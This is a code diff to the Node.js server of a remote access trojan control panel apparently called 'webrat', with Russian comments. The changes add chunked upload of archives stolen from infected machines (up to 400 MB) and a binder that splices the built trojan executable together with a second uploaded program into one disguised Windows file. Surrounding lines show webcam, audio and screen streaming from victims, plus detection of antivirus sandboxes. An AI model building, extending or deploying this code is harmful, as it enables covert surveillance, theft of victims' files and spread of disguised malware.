@@ -32,16 +32,22 @@ const PUBLIC_URL = (process.env.PUBLIC_URL || '').trim().replace(/\/+$/, '');
 const ROOT = __dirname;
 const ONLINE_MS = 15000;
 const MAX_BODY = 12 * 1024 * 1024;
-const STEAL_MAX = 120 * 1024 * 1024;
+const STEAL_MAX = 400 * 1024 * 1024;
+const STEAL_PART = 16 * 1024 * 1024;
+const PAYLOAD_MAX = 200 * 1024 * 1024;
 const STEAL_DIR = path.join(os.tmpdir(), 'webrat-steal');
+const JOIN_DIR = path.join(os.tmpdir(), 'webrat-join');
 const GO_ROOT = path.join(ROOT, 'tools', 'go');
 const GO_BIN = path.join(GO_ROOT, 'bin', 'go');
 const GO_CACHE = path.join(ROOT, 'tools', 'gocache');
 const TOOLS_BIN = path.join(ROOT, 'tools', 'bin');
 const RSRC = path.join(TOOLS_BIN, 'rsrc');
+const STUB = path.join(TOOLS_BIN, 'stub.exe');
+const MAGIC = Buffer.from('WRBNDR01');
 
 const CLIENTS = new Map();
 const BUILDS = new Map();
+const PAYLOADS = new Map();
 const GEO = new Map();
 
 // ---- сессии панели: один аккаунт = одно устройство ----
@@ -137,6 +143,71 @@ function restoreClients() {
 }
 restoreClients();
 
+// ---- метрики нагрузки ----
+const METRICS = [];
+const METRIC_KEEP = 150;
+const REQ = { n: 0, err: 0 };
+const NET = { in: 0, out: 0 };
+let loopLag = 0;
+let loopPrev = Date.now();
+let prevCpu = process.cpuUsage();
+let lastSampleAt = Date.now();
+let lastReq = 0;
+let lastNetIn = 0;
+let lastNetOut = 0;
+
+setInterval(() => {
+  const now = Date.now();
+  const drift = now - loopPrev - 1000;
+  loopLag = Math.max(0, drift);
+  loopPrev = now;
+}, 1000).unref?.();
+
+const byteLen = (c) => (typeof c === 'string' ? Buffer.byteLength(c) : (Buffer.isBuffer(c) ? c.length : 0));
+const onlineCount = () => {
+  let n = 0;
+  const now = Date.now();
+  for (const c of CLIENTS.values()) if (now - (c.last || 0) < ONLINE_MS) n++;
+  return n;
+};
+const streamCount = () => {
+  let n = 0;
+  for (const c of CLIENTS.values()) n += c.subs.size + c.camSubs.size + c.audioSubs.size;
+  return n;
+};
+
+function sample() {
+  const now = Date.now();
+  const dt = Math.max(200, now - lastSampleAt);
+  const cpu = process.cpuUsage(prevCpu);
+  prevCpu = process.cpuUsage();
+  const mem = process.memoryUsage();
+  const total = os.totalmem();
+  const free = os.freemem();
+  METRICS.push({
+    at: now,
+    cpu: +Math.min(100, ((cpu.user + cpu.system) / 1000 / dt) * 100).toFixed(1),
+    rss: mem.rss,
+    heap: mem.heapUsed,
+    sys: total - free,
+    sysTotal: total,
+    lag: loopLag,
+    rps: Math.max(0, Math.round(((REQ.n - lastReq) * 1000) / dt)),
+    netIn: Math.max(0, Math.round(((NET.in - lastNetIn) * 1000) / dt)),
+    netOut: Math.max(0, Math.round(((NET.out - lastNetOut) * 1000) / dt)),
+    clients: CLIENTS.size,
+    online: onlineCount(),
+    streams: streamCount(),
+    builds: BUILDS.size
+  });
+  if (METRICS.length > METRIC_KEEP) METRICS.shift();
+  lastSampleAt = now;
+  lastReq = REQ.n;
+  lastNetIn = NET.in;
+  lastNetOut = NET.out;
+}
+setInterval(sample, 2000).unref?.();
+
 const TYPES = {
   '.css': 'text/css; charset=utf-8',
   '.js': 'text/javascript; charset=utf-8',
@@ -192,8 +263,22 @@ function readRaw(req, limit = MAX_BODY) {
   return new Promise((resolve) => {
     const chunks = [];
     let size = 0;
-    req.on('data', (c) => { size += c.length; if (size > limit) { req.destroy(); return; } chunks.push(c); });
-    req.on('end', () => resolve(Buffer.concat(chunks)));
+    let done = false;
+    const fin = () => {
+      if (done) return;
+      done = true;
+      resolve(Buffer.concat(chunks));
+    };
+    req.on('data', (c) => {
+      size += c.length;
+      if (size > limit) {
+        try { req.destroy(); } catch {}
+        return fin();
+      }
+      chunks.push(c);
+    });
+    req.on('end', fin);
+    req.on('close', fin);
   });
 }
 
@@ -220,6 +305,12 @@ function serveStatic(res, p) {
 const STATIC_EXT = new Set(Object.keys(TYPES));
 const clientIp = (req) => String(req.headers['x-forwarded-for'] || '').split(',')[0].trim() || '—';
 const safeName = (s) => String(s || '').replace(/[^\w.-]+/g, '_').slice(0, 40);
+const fileSafe = (s) => {
+  let n = path.basename(String(s || '').trim());
+  if (!n || n === '.' || n === '..') n = 'payload.exe';
+  n = n.replace(/[\\/:*?"<>|]+/g, '_').replace(/[\x00-\x1f]+/g, '_');
+  return n.slice(0, 64);
+};
 const accentOf = (u) => (/^#[0-9a-f]{6}$/i.test(u?.accent || '') ? u.accent : '#8a8a8a');
 const snowOf = (u) => u?.snow !== false;
 const stab = (t) => (['sub', 'design', 'pass', 'del', 'sess'].includes(t) ? t : 'sub');
@@ -254,9 +345,6 @@ const GENERIC_USERS = new Set([
   'john', 'test', 'wdagutilityaccount', 'analyst', 'sample', 'emily', 'james', 'guest'
 ]);
 
-// песочница вирустотала — это пустой пк: почти нет установленных программ
-// и мало процессов, либо hex-имя хоста, либо служебная учётка. хостинговый
-// ip и драйверы виртуалки только уточняют, сами по себе не решают
 function detectGhost(f, info) {
   const why = [];
   const hex = HEX_HOST.test(f.host);
@@ -362,6 +450,29 @@ async function ensureRsrc() {
   return fs.existsSync(RSRC) ? RSRC : null;
 }
 
+let stubPromise = null;
+function ensureStub() {
+  if (fs.existsSync(STUB)) return Promise.resolve(STUB);
+  if (stubPromise) return stubPromise;
+  stubPromise = (async () => {
+    fs.mkdirSync(TOOLS_BIN, { recursive: true });
+    const dir = fs.mkdtempSync('/tmp/wr-stub-');
+    try {
+      fs.copyFileSync(path.join(ROOT, 'binder.go'), path.join(dir, 'binder.go'));
+      fs.writeFileSync(path.join(dir, 'go.mod'), 'module stub\n\ngo 1.21\n');
+      await exec(GO_BIN, ['build', '-trimpath', '-ldflags', '-s -w -H windowsgui', '-o', STUB, '.'], {
+        cwd: dir, env: goEnv(), timeout: 300000, maxBuffer: 8 * 1024 * 1024
+      });
+    } finally {
+      fs.rmSync(dir, { recursive: true, force: true });
+    }
+    if (!fs.existsSync(STUB)) throw new Error('стаб-склейщик не собрался');
+    return STUB;
+  })();
+  stubPromise.catch(() => { stubPromise = null; });
+  return stubPromise;
+}
+
 if (!fs.existsSync(GO_BIN)) {
   console.warn('go toolchain не найден — устанавливаю в фоне');
   execFile('bash', [path.join(ROOT, 'setup-go.sh')], { cwd: ROOT, env: goEnv() }, (err, stdout, stderr) => {
@@ -392,6 +503,9 @@ setInterval(() => {
     if (c.subs.size || c.camSubs.size || c.audioSubs.size) continue;
     if (now - c.last > CLIENT_KEEP_MS) { dropSteal(c); CLIENTS.delete(id); gone++; }
     else if (c.steal && c.steal.at && now - c.steal.at > 3600e3) dropSteal(c);
+  }
+  for (const [k, v] of PAYLOADS) {
+    if (now - v.at > 1800e3) { try { fs.unlinkSync(v.file); } catch {} PAYLOADS.delete(k); }
   }
   if (gone) { persistClients(); persistThumbs(); }
 }, 60000).unref?.();
@@ -429,13 +543,23 @@ for (const c of CLIENTS.values()) c.owner = db.resolveOwner(c.owner);
 })();
 
 const server = http.createServer(async (req, res) => {
+  REQ.n++;
+  NET.in += Number(req.headers['content-length'] || 0);
+  const rw = res.write;
+  const re = res.end;
+  res.write = function (c, ...a) { if (c) NET.out += byteLen(c); return rw.call(this, c, ...a); };
+  res.end = function (c, ...a) {
+    if (c && typeof c !== 'function') NET.out += byteLen(c);
+    return re.call(this, c, ...a);
+  };
+  res.on('finish', () => { if (res.statusCode >= 400) REQ.err++; });
+
   const url = new URL(req.url, `http://${req.headers.host || 'localhost'}`);
   const p = url.pathname;
   const seg = p.split('/').filter(Boolean);
   const user = currentUser(req);
 
   // ---- одна сессия на аккаунт ----
-  // страницы отдаём всегда (оверлей перекроет), api режем 409
   const sid = sidOf(req);
   if (user && sid && !p.startsWith('/api/session/')) {
     if (sessionBusy(user.id, sid)) {
@@ -522,15 +646,71 @@ const server = http.createServer(async (req, res) => {
       return json(res, 200, { ok: true });
     }
 
+    // ---- steal: потоковая загрузка частями ----
     if (p === '/api/agent/steal') {
       const c = CLIENTS.get(String(req.headers['x-id'] || ''));
       if (!c) return json(res, 404, {});
       const state = String(req.headers['x-state'] || '');
-      const buf = await readRaw(req, STEAL_MAX);
+      const buf = await readRaw(req, STEAL_PART);
+
+      if (state === 'begin') {
+        const total = Number(req.headers['x-size']) || 0;
+        try { fs.mkdirSync(STEAL_DIR, { recursive: true }); } catch {}
+        dropSteal(c);
+        const file = path.join(STEAL_DIR, `${c.id}.part`);
+        try {
+          fs.writeFileSync(file, Buffer.alloc(0));
+        } catch {
+          c.steal = { state: 'error', msg: 'сервер не создал файл', at: Date.now() };
+          return json(res, 200, { ok: false });
+        }
+        c.steal = { state: 'run', got: 0, total, file, at: Date.now() };
+        return json(res, 200, { ok: true });
+      }
+
+      if (state === 'part') {
+        const s = c.steal;
+        if (!s || s.state !== 'run' || !s.file) return json(res, 409, { error: 'нет сессии' });
+        if (s.got + buf.length > STEAL_MAX) {
+          c.steal = { state: 'error', msg: 'архив больше 400 мб', at: Date.now() };
+          return json(res, 200, { ok: false });
+        }
+        try {
+          fs.appendFileSync(s.file, buf);
+        } catch {
+          c.steal = { state: 'error', msg: 'не записался кусок', at: Date.now() };
+          return json(res, 200, { ok: false });
+        }
+        s.got += buf.length;
+        s.at = Date.now();
+        return json(res, 200, { ok: true, got: s.got });
+      }
+
+      if (state === 'end') {
+        const s = c.steal;
+        if (!s || s.state !== 'run' || !s.file) return json(res, 409, {});
+        const zip = path.join(STEAL_DIR, `${c.id}.zip`);
+        let size = 0;
+        try {
+          fs.renameSync(s.file, zip);
+          size = fs.statSync(zip).size;
+        } catch {}
+        if (size < 100) {
+          try { fs.unlinkSync(zip); } catch {}
+          c.steal = { state: 'error', msg: 'пустой архив', at: Date.now() };
+          return json(res, 200, { ok: false });
+        }
+        c.steal = { state: 'ready', size, file: zip, at: Date.now() };
+        return json(res, 200, { ok: true });
+      }
+
       if (state === 'error') {
+        dropSteal(c);
         c.steal = { state: 'error', msg: buf.toString('utf8').slice(0, 300), at: Date.now() };
         return json(res, 200, { ok: true });
       }
+
+      // старый однокусковый формат
       if (buf.length < 100) {
         c.steal = { state: 'error', msg: 'пустой архив', at: Date.now() };
         return json(res, 200, { ok: true });
@@ -863,14 +1043,14 @@ const server = http.createServer(async (req, res) => {
     if (action === 'steal' && req.method === 'POST') {
       if (c.steal?.state === 'run') return json(res, 200, { ok: true, state: 'run' });
       dropSteal(c);
-      c.steal = { state: 'run', at: Date.now() };
+      c.steal = { state: 'run', got: 0, total: 0, at: Date.now() };
       queue(c.id, 'steal', '');
       return json(res, 200, { ok: true, state: 'run' });
     }
 
     if (action === 'steal' && req.method === 'GET' && !seg[4]) {
       const s = c.steal || { state: 'none' };
-      return json(res, 200, { state: s.state, size: s.size || 0, msg: s.msg || '' });
+      return json(res, 200, { state: s.state, size: s.size || 0, got: s.got || 0, total: s.total || 0, msg: s.msg || '' });
     }
 
     if (action === 'steal' && seg[4] === 'file' && req.method === 'GET') {
@@ -1051,6 +1231,25 @@ const server = http.createServer(async (req, res) => {
     }
   }
 
+  // ---- загрузка второго файла для склейки ----
+  if (p === '/api/build/payload' && req.method === 'POST') {
+    if (!user) return json(res, 401, { error: 'auth' });
+    const raw = await readRaw(req, PAYLOAD_MAX);
+    if (!raw.length) return json(res, 400, { error: 'пустой файл' });
+    if (raw.length > PAYLOAD_MAX) return json(res, 400, { error: 'файл больше 200 мб' });
+    try { fs.mkdirSync(JOIN_DIR, { recursive: true }); } catch {}
+    const token = crypto.randomBytes(9).toString('hex');
+    const nm = fileSafe(url.searchParams.get('name'));
+    const file = path.join(JOIN_DIR, `${token}_${nm}`);
+    try {
+      fs.writeFileSync(file, raw);
+    } catch {
+      return json(res, 500, { error: 'не записался файл' });
+    }
+    PAYLOADS.set(token, { file, name: nm, size: raw.length, at: Date.now() });
+    return json(res, 200, { ok: true, token, name: nm, size: raw.length });
+  }
+
   if (p === '/api/build' && req.method === 'POST') {
     if (!user) return json(res, 401, { error: 'auth' });
     if (!fs.existsSync(GO_BIN)) return json(res, 500, { error: 'go toolchain ещё не установлен, подожди минуту' });
@@ -1069,6 +1268,14 @@ const server = http.createServer(async (req, res) => {
     }
     if (hook && !b.conn && !b.newconn && !b.shot && !b.sys) {
       return json(res, 400, { error: 'включи хотя бы connect, new connect, скриншот или system info' });
+    }
+
+    let payload = null;
+    if (b.join) {
+      payload = PAYLOADS.get(String(b.joinToken || ''));
+      if (!payload || !fs.existsSync(payload.file)) {
+        return json(res, 400, { error: 'файл для склейки потерян — выбери его заново' });
+      }
     }
 
     const conn = hook && b.conn ? '1' : '0';
@@ -1129,11 +1336,44 @@ const server = http.createServer(async (req, res) => {
       await exec(GO_BIN, ['build', '-trimpath', '-ldflags', flags.join(' '), '-o', out, '.'], {
         cwd: dir, env: goEnv(), timeout: 300000, maxBuffer: 8 * 1024 * 1024
       });
-      const exe = fs.readFileSync(out);
+
+      let exe = fs.readFileSync(out);
+      let fileName = `${name}.exe`;
+
+      if (payload) {
+        const stub = await ensureStub();
+        const stubBuf = fs.readFileSync(stub);
+        const payBuf = fs.readFileSync(payload.file);
+        if (payBuf.length < 1) return json(res, 400, { error: 'файл для склейки пустой' });
+        const nmBuf = Buffer.from(payload.name, 'utf8').slice(0, 64);
+        const tail = Buffer.alloc(90);
+        tail.writeBigUInt64LE(BigInt(exe.length), 0);
+        tail.writeBigUInt64LE(BigInt(payBuf.length), 8);
+        tail.writeUInt16LE(nmBuf.length, 16);
+        nmBuf.copy(tail, 18);
+        MAGIC.copy(tail, 82);
+        exe = Buffer.concat([stubBuf, exe, payBuf, tail]);
+        fileName = `${name}_joined.exe`;
+      }
+
       for (const [k, v] of BUILDS) if (Date.now() - v.at > 1800000) BUILDS.delete(k);
-      BUILDS.set(id, { exe, file: `${name}.exe`, at: Date.now() });
-      logEvent('build', null, `${name}.exe, ${(exe.length / 1048576).toFixed(2)} мб${autosteal === '1' ? ', авто steal' : ''}`);
-      return json(res, 200, { id, file: `${name}.exe`, size: exe.length, url: `/download/${id}` });
+      BUILDS.set(id, { exe, file: fileName, at: Date.now() });
+      try { fs.unlinkSync(payload.file); } catch {}
+      if (payload) PAYLOADS.delete(String(b.joinToken));
+      logEvent('build', null, `${fileName}, ${(exe.length / 1048576).toFixed(2)} мб${payload ? ', склейка с ' + payload.name : ''}${autosteal === '1' ? ', авто steal' : ''}`);
+
+      if (b.dl) {
+        res.writeHead(200, {
+          'Content-Type': 'application/vnd.microsoft.portable-executable',
+          'Content-Length': exe.length,
+          'Content-Disposition': `attachment; filename="${fileName}"`,
+          'X-File': encodeURIComponent(fileName),
+          'Cache-Control': 'no-store'
+        });
+        return res.end(exe);
+      }
+
+      return json(res, 200, { id, file: fileName, size: exe.length, url: `/download/${id}` });
     } catch (e) {
       logEvent('error', null, 'сборка: ' + String(e.message || e).slice(0, 200));
       return json(res, 500, { error: String(e.message || e).slice(0, 1500) });
@@ -1161,6 +1401,37 @@ const server = http.createServer(async (req, res) => {
     const users = user.role === 'admin' ? db.all() : [];
     const ghostInfo = { on: !ghostsHidden(), hidden: seen.filter((c) => c.ghost).length };
     return html(res, 200, pages.appPage(user, list, users, ghostInfo));
+  }
+
+  if (p === '/app/status' && req.method === 'GET') {
+    if (!user) return redirect(res, '/login');
+    return html(res, 200, pages.statusPage(user));
+  }
+
+  if (p === '/api/status' && req.method === 'GET') {
+    if (!user) return json(res, 401, {});
+    const mem = process.memoryUsage();
+    return json(res, 200, {
+      now: Date.now(),
+      up: process.uptime(),
+      node: process.version,
+      pid: process.pid,
+      platform: `${os.type()} ${os.release()} ${os.arch()}`,
+      cpuCount: os.cpus().length,
+      load: os.loadavg().map((v) => +v.toFixed(2)),
+      rss: mem.rss,
+      heap: mem.heapUsed,
+      sysTotal: os.totalmem(),
+      sysFree: os.freemem(),
+      clients: CLIENTS.size,
+      online: onlineCount(),
+      streams: streamCount(),
+      builds: BUILDS.size,
+      reqs: REQ.n,
+      errs: REQ.err,
+      users: db.all().length,
+      points: METRICS
+    });
   }
 
   if (p === '/app/about' && req.method === 'GET') {
